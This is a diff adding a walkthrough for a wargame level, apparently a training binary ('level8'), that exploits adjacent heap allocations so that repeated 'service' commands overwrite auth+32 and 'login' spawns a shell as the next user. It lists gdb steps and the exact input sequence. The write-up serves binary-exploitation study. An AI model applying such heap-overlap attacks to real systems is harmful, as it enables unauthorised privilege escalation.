@@ -1,0 +1,43 @@
+========================================
+level8 walkthrough
+========================================
+Goal: on "login", if the value at auth+32 is non-zero, system() runs. auth can't be overflowed
+      directly, so grow service until its writes reach auth+32 (heap overlap).
+Bug:  auth and service are malloc'd adjacently on the heap; service grows each time it's called.
+
+NOTE: input is STDIN (interactive). Run it normally (not gdb) and type the commands in order.
+
+
+-- STEP 1: Check behavior --
+[shell]
+./level8
+coucou
+Note: always "(nil), (nil)". It prints the two pointers auth and service, both still NULL.
+
+
+-- STEP 2: Understand the logic --
+[GDB]
+gdb level8
+pdisas main
+Note: assembly is long and repetitive -> rewrite as C pseudo-code to see the logic.
+      Commands: auth (alloc + copy) / service (grow) / reset / del / login.
+      login: if auth+32 is non-zero -> system().
+
+
+-- STEP 3: Exploit interactively --
+[interactive] (start ./level8, then type these lines in order)
+auth test
+service aaaaaaaaaaaa
+login
+service
+login
+Note:
+  auth test        -> allocates auth (prints its address, e.g. 0x804a008)
+  service aaaa...   -> allocates service (e.g. 0x804a018; only 0x10 from auth = adjacent)
+  login             -> auth+32 still 0 -> "Password:" (fails)
+  service           -> grows service (e.g. 0x804a028; writes now reach auth+32)
+  login             -> "$" (auth+32 is now non-zero -> shell)
+whoami -> level9
+
+One-liner: "auth can't be overflowed directly, but auth and service are adjacent on the heap.
+            Growing service repeatedly makes its writes reach auth+32, so login runs system()."
